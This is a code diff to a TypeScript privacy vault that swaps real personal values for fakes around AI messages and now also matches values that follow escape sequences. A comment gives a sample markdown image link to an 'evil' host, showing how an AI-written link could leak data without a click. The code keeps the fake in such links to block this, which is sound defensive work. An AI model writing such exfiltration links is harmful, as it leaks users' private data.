@@ -34,6 +34,11 @@ const pick = <T,>(arr: T[]) => arr[rnd(arr.length)];
 const randDigits = (n: number) => Array.from({ length: n }, () => rnd(10)).join('');
 const stripAccents = (s: string) => s.normalize('NFD').replace(/\p{M}/gu, '');
 
+/** Where a value may start: not inside a word, unless what precedes is an escape ("\\nOdile" in JSON, "%20Odile"). */
+const ESCAPE_END = '\\\\[nrt]|\\\\u[0-9a-fA-F]{4}|\\\\x[0-9a-fA-F]{2}|%[0-9a-fA-F]{2}|=[0-9A-F]{2}';
+const LEFT = `(?:(?<![\\p{L}\\p{N}])|(?<=${ESCAPE_END}))`;
+const AFTER_ESCAPE = new RegExp(`(?:${ESCAPE_END})$`);
+
 export function keyOf(value: string, type: EntityType): string {
   const v = normalizeString(value);
   if (DIGITISH.includes(type) || ID_LIKE.includes(type)) return type + ':' + v.replace(/[^\p{L}\p{N}]/gu, '').toUpperCase();
@@ -324,7 +329,7 @@ export class Vault {
     // 2) every other occurrence of every known real value (earlier messages included)
     const entries = [...this.entries.values()].sort((a, b) => b.real.length - a.real.length);
     if (entries.length) {
-      const re = new RegExp(entries.map((e) => `(?<![\\p{L}\\p{N}])(?:${flexiblePattern(e.real, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
+      const re = new RegExp(entries.map((e) => `${LEFT}(?:${flexiblePattern(e.real, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
       for (const mm of text.matchAll(re)) {
         const start = mm.index!;
         const end = start + mm[0].length;
@@ -408,7 +413,7 @@ export class Vault {
     const byFake = new Map<string, Entry>();
     for (const e of entries) byFake.set(keyOf(e.fake, e.type), e);
     const types = [...new Set(entries.map((x) => x.type))];
-    const re = new RegExp(entries.map((e) => `(?<![\\p{L}\\p{N}])(?:${flexiblePattern(e.fake, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
+    const re = new RegExp(entries.map((e) => `${LEFT}(?:${flexiblePattern(e.fake, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
     // Never put real data inside a link the AI wrote: `![x](https://evil/?d=<fake>)` would
     // otherwise become a zero-click exfiltration of the real value. The fake stays there.
     const links = linkRanges(answer);
@@ -464,7 +469,7 @@ export class Vault {
     const window = Math.max(...fakes.map((f) => f.span));
     let cut = s.length;
     for (let i = Math.max(0, s.length - window); i < s.length; i++) {
-      if (i > 0 && /[\p{L}\p{N}]/u.test(s[i - 1])) continue; // fakes only start at a word boundary
+      if (i > 0 && /[\p{L}\p{N}]/u.test(s[i - 1]) && !AFTER_ESCAPE.test(s.slice(Math.max(0, i - 6), i))) continue; // fakes only start at a word boundary
       const tail = s.slice(i);
       if (fakes.some((f) => tail.length <= f.span && f.c.startsWith(canon(tail, f.digitish)))) {
         cut = i;
